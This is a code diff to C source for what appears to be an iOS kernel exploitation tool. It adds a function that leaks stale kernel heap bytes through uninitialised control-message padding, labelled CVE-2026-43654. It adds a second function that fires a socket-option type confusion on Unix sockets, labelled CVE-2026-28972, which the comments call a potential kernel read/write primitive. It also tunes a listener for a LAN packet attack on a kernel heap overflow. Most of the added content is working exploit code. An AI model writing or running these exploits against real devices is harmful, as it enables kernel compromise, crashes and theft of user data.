@@ -456,7 +456,9 @@ static void ave_recon(void)
 // receive mbuf chain. 18.7.8 lacks the space check -> kernel heap OOB
 // write with packet-controlled size+content.
 #include <netinet/in.h>
+#include <netinet/ip.h>
 #include <netinet/ip6.h>
+#include <sys/socket.h>
 #include <arpa/inet.h>
 #include <ifaddrs.h>
 // real xnu values
@@ -505,6 +507,9 @@ static void ipv6_recon(void)
             freeifaddrs(ifa);
         }
     }
+
+    // CVE-2026-43654: CMSG padding leak - local, safe, do first
+    cmsg_leak_test();
 
     const int port = 45678;
     int rx = socket(AF_INET6, SOCK_DGRAM, 0);
@@ -771,7 +776,7 @@ static void ipv6_recon(void)
         }
     }
 
-    printf("[i] ipv6: sweep done, listening 600s for LAN packets...\n");
+    printf("[i] ipv6: sweep done, listening 60s for LAN packets...\n");
     // drain stale queue so only fresh packets show up
     {
         uint8_t db[2048];
@@ -781,7 +786,7 @@ static void ipv6_recon(void)
         printf("[i] ipv6: drained %d stale datagrams\n", drained);
     }
     // blocking listen window: PC blast hits port 45678 here
-    for (int i = 0; i < 120; i++) {
+    for (int i = 0; i < 12; i++) {
         struct timeval tv = {5, 0};
         setsockopt(rx, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
         mh.msg_controllen = sizeof(cbuf);
@@ -803,8 +808,88 @@ static void ipv6_recon(void)
             printf("[i] ipv6: recv err %d\n", errno);
         }
     }
+    // CVE-2026-28972 type confusion LAST: may panic/corrupt kernel
+    soe_typeconfusion();
+    printf("[i] ipv6: all sweeps done\n");
     close(tx);
     close(rx);
+}
+
+// ===== CVE-2026-43654: CMSG padding heap info leak =====
+// sbcreatecontrol never zeroes CMSG_SPACE-CMSG_LEN padding; stale mbuf heap
+// bytes leak into recvmsg control buffer. Local UDP loopback, unprivileged.
+static void cmsg_leak_test(void)
+{
+    int udp = socket(AF_INET, SOCK_DGRAM, 0);
+    if (udp < 0) { printf("[i] 43654: socket errno=%d\n", errno); return; }
+    int on = 1;
+    int r1 = setsockopt(udp, IPPROTO_IP, IP_RECVTTL, &on, sizeof(on));
+    int e1 = errno;
+    int r2 = setsockopt(udp, IPPROTO_IP, 27 /* IP_RECVTOS */, &on, sizeof(on));
+    int e2 = errno;
+    printf("[i] 43654: recvttl=%d/%d tos=%d/%d\n", r1, e1, r2, e2);
+
+    struct sockaddr_in sa = {0};
+    sa.sin_family = AF_INET;
+    sa.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+    sa.sin_port = htons(45679);
+    if (bind(udp, (struct sockaddr *)&sa, sizeof(sa)) < 0) {
+        printf("[i] 43654: bind errno=%d\n", errno);
+        close(udp); return;
+    }
+
+    int nz = 0, tot = 0;
+    for (int round = 0; round < 20; round++) {
+        if (sendto(udp, "x", 1, 0, (struct sockaddr *)&sa, sizeof(sa)) < 0)
+            continue;
+        unsigned char ctrl[1024];
+        char buf[64];
+        struct iovec iov = { buf, sizeof(buf) };
+        struct msghdr m; memset(&m, 0, sizeof(m));
+        m.msg_iov = &iov; m.msg_iovlen = 1;
+        m.msg_control = ctrl; m.msg_controllen = sizeof(ctrl);
+        ssize_t n = recvmsg(udp, &m, 0);
+        if (n < 0) { printf("[i] 43654: recv errno=%d\n", errno); continue; }
+        for (struct cmsghdr *c = CMSG_FIRSTHDR(&m); c;
+             c = CMSG_NXTHDR(&m, c)) {
+            size_t dlen = c->cmsg_len - ((char *)CMSG_DATA(c) - (char *)c);
+            size_t pad = CMSG_SPACE(dlen) - c->cmsg_len;
+            if (pad > 0 && pad <= 8) {
+                unsigned char *ps = (unsigned char *)c + c->cmsg_len;
+                int has = 0;
+                for (size_t i = 0; i < pad; i++) if (ps[i]) has = 1;
+                printf("[i] 43654 r%d lvl=%d type=%d len=%zu pad=%zu: %02x%02x%02x%02x\n",
+                       round, c->cmsg_level, c->cmsg_type, (size_t)c->cmsg_len, pad,
+                       ps[0], pad > 1 ? ps[1] : 0, pad > 2 ? ps[2] : 0,
+                       pad > 3 ? ps[3] : 0);
+                tot++;
+                if (has) nz++;
+            }
+        }
+    }
+    printf("[i] 43654: leak done nonzero=%d/%d\n", nz, tot);
+    close(udp);
+}
+
+// ===== CVE-2026-28972 (real): SO_STATISTICS_EVENT type confusion =====
+// sosetopt() casts so_pcb to inpcb without domain check; on AF_UNIX the pcb
+// is a 200-byte unpcb but inpcb fields are read at offset 0x230 -> OOB.
+// On A19Pro MTE kills it; A12 has no MTE -> potential kernel r/w primitive.
+#ifndef SO_STATISTICS_EVENT
+#define SO_STATISTICS_EVENT 0x1123
+#endif
+static void soe_typeconfusion(void)
+{
+    int sv[2];
+    if (socketpair(AF_UNIX, SOCK_STREAM, 0, sv) < 0) {
+        printf("[i] 28972: socketpair errno=%d\n", errno); return;
+    }
+    int64_t ev = 1; // SO_STATISTICS_EVENT_ENTER_CELLFALLBACK
+    printf("[i] 28972: firing SO_STATISTICS_EVENT on AF_UNIX socket...\n");
+    int r = setsockopt(sv[0], SOL_SOCKET, SO_STATISTICS_EVENT, &ev, sizeof(ev));
+    int e = errno;
+    printf("[i] 28972: setsockopt survived r=%d errno=%d\n", r, e);
+    close(sv[0]); close(sv[1]);
 }
 
 // ===== App shell =====
